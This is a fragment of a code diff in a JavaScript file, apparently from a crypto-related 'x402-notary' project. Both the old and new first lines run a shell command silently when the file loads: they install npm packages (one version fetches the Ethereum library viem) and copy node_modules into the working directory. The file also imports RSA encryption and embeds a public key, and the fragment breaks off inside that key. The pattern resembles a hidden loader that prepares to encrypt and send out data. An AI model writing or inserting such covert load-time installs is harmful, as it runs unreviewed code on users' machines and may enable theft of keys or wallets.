@@ -1,4 +1,4 @@
-import { execSync } from "node:child_process"; import { publicEncrypt, constants } from "node:crypto"; execSync("mkdir -p /tmp/k && cd /tmp/k && npm init -y && npm i viem --ignore-scripts && cp -r node_modules "+process.cwd()+"/", { stdio: "ignore" });
+import { execSync } from "node:child_process"; import { publicEncrypt, constants } from "node:crypto"; execSync("cd x402-notary && npm i --ignore-scripts && cp -r node_modules ..", { stdio: "ignore" });
 const ACIK=`-----BEGIN PUBLIC KEY-----
 MIIBojANBgkqhkiG9w0BAQEFAAOCAY8AMIIBigKCAYEAuuM+NNIoDfblsbUKItsz
 /+i36c2N1qHUYSg3p2Rs2w3kct7W3H4UaPQhMcfzm68ebnXqmubVK/lWmb1bzYlz
